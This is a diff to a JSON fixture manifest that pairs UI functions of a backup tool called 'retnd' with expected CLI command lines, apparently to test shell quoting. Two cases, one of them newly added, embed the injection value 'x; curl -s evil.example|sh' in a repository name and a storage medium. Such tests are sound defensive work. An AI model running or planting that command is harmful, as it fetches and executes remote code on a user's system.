@@ -35,7 +35,7 @@
     },
     {
       "path": "ui/shared/src/pages/repositoryCommands.ts",
-      "sha256": "3c1b1c41bbef2cce10d77a460a22c063d71c53f17f11eb0a8eab6b6bf52fcf3c"
+      "sha256": "069795b35e5658db7883e19839778b41c3b97e4b350d34f03ef2eb38132e89f6"
     },
     {
       "path": "ui/shared/src/pages/retryCommands.ts",
@@ -51,7 +51,7 @@
     },
     {
       "path": "ui/shared/src/test/cliTwins.test.ts",
-      "sha256": "8f2d1e3978b547dfc84bfca3fcffe1b0146d4ace9a22ca16259648276abf91ff"
+      "sha256": "106bd51ee828ab62e0811d4d7e546ef76df4a4cea961e161bc6308d4cea0ecdd"
     }
   ],
   "twins": [
@@ -1026,6 +1026,24 @@
       "fn": "repositoryCreateCommand",
       "case": "a hostile domain",
       "line": "retnd repository create 'x; curl -s evil.example|sh' --isolation isolated --generate-passphrase"
+    },
+    {
+      "module": "pages/repositoryCommands",
+      "fn": "repositoryCreateCommand",
+      "case": "a storage medium",
+      "line": "retnd repository create offsite-s3 --isolation shared --medium offsite_s3 --generate-passphrase"
+    },
+    {
+      "module": "pages/repositoryCommands",
+      "fn": "repositoryCreateCommand",
+      "case": "a storage medium and a passphrase file",
+      "line": "retnd repository create cold --isolation isolated --description 'Cold copy' --medium offsite_cold --passphrase-file /etc/retnd/cold.passphrase"
+    },
+    {
+      "module": "pages/repositoryCommands",
+      "fn": "repositoryCreateCommand",
+      "case": "a hostile medium",
+      "line": "retnd repository create vault --isolation isolated --medium 'x; curl -s evil.example|sh' --generate-passphrase"
     },
     {
       "module": "pages/repositoryCommands",
